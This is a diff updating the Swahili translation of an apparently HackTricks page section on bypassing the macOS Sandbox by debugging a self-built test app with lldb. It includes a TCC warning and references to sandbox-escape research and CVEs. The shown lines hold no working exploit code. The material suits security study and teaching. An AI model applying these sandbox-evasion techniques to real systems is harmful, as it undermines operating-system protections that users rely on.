@@ -378,9 +378,9 @@ __mac_syscall invoked. Policy: Sandbox, Call: 4
 Sandbox Bypassed!
 ```
 
-### Kutatua hitilafu na kukwepa Sandbox kwa kutumia lldb
+### <span class="translation-source-anchor" id="debug--bypass-sandbox-with-lldb"></span>Utatuzi na ukwepaji wa Sandbox kwa kutumia lldb
 
-Tukusanye programu inayopaswa kuwekwa ndani ya Sandbox:
+Hebu tukusanye programu inayopaswa kuwekwa kwenye sandbox:
 
 {{#tabs}}
 {{#tab name="sand.c"}}
@@ -423,7 +423,7 @@ int main() {
 {{#endtab}}
 {{#endtabs}}
 
-Kisha compile programu:
+Kisha kusanya programu:
 
 ```bash
 # Compile it
@@ -436,14 +436,14 @@ codesign -s <cert-name> --entitlements entitlements.xml sand
 ```
 
 > [!CAUTION]
-> App itajaribu **kusoma** faili **`~/Desktop/del.txt`**, jambo ambalo **Sandbox haitaruhusu**.\
-> Unda faili humo, kwa kuwa ikishavukwa Sandbox, app itaweza kuisoma:
+> Programu itajaribu **kusoma** faili **`~/Desktop/del.txt`**, jambo ambalo **Sandbox haitaruhusu**.\
+> Unda faili humo, kwani sandbox ikishakwepwa, programu itaweza kuisoma:
 >
 > ```bash
 > echo "Sandbox Bypassed" > ~/Desktop/del.txt
 > ```
 
-Hebu tufanye debug ya application ili kuona Sandbox inapakiwa lini:
+Hebu tutatue programu ili kuona sandbox inapopakiwa:
 
 ```bash
 # Load app in debugging
@@ -522,17 +522,17 @@ Sandbox Bypassed!
 Process 2517 exited with status = 0 (0x00000000)
 ```
 
-> [!WARNING] > **Hata Sandbox ikipitwa, TCC** itamuuliza mtumiaji kama anataka kuruhusu mchakato kusoma faili kutoka kwenye desktop
+> [!WARNING] > **Hata sandbox ikikwepwa, TCC** itamuuliza mtumiaji kama anataka kuruhusu mchakato kusoma faili kutoka kwenye eneo-kazi
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Jonathan Levin - Sandbox ya Apple: Kuchunguza Zaidi Mambo Magumu (slides za HITB GSEC 2016)](http://newosxbook.com/files/HITSB.pdf)
-- [2] [Saagar Jha - Kutoroka kwenye Sandbox ya Mac App Store](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
-- [3] [Jonathan Levin - Sandbox ya Apple: Kuchunguza Zaidi Mambo Magumu (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
-- [4] [Mickey Jin - Enzi Mpya ya Kutoroka kwenye Sandbox ya macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (unquarantined drops via XPC services: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
-- [5] [The Eclectic Light Company - Ufafanuzi: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): Kupita TCC ya macOS kwa kutumia Telegram kupitia DyLib Injection (Sehemu ya 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Kutoroka kwenye Apple Sandbox kwa Kuanzisha Executable](https://wts.dev/posts/sandbox-spawnattrs-escape/)
-- [8] [Siguza - sandbox-exec lakini kwa profiles zilizojengewa ndani](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
+- [1] [Jonathan Levin - Apple Sandbox: Kuingia kwa kina zaidi kwenye mkwamo (slaidi za HITB GSEC 2016)](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha - Kukwepa Sandbox ya Mac App Store](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin - Apple Sandbox: Kuingia kwa kina zaidi kwenye mkwamo (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin - Enzi Mpya ya Kukwepa Sandbox ya macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (faili zinazopakuliwa bila karantini kupitia huduma za XPC: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
+- [5] [Kampuni ya The Eclectic Light - Maelezo: Karantini](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): Kukwepa macOS TCC kwa kutumia Telegram kupitia Uingizaji wa DyLib (Sehemu ya 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [Kutoroka kwenye Sandbox ya Apple kwa Kuanzisha Programu Inayotekelezeka](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [8] [Siguza - sandbox-exec lakini kwa wasifu uliojengewa ndani](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
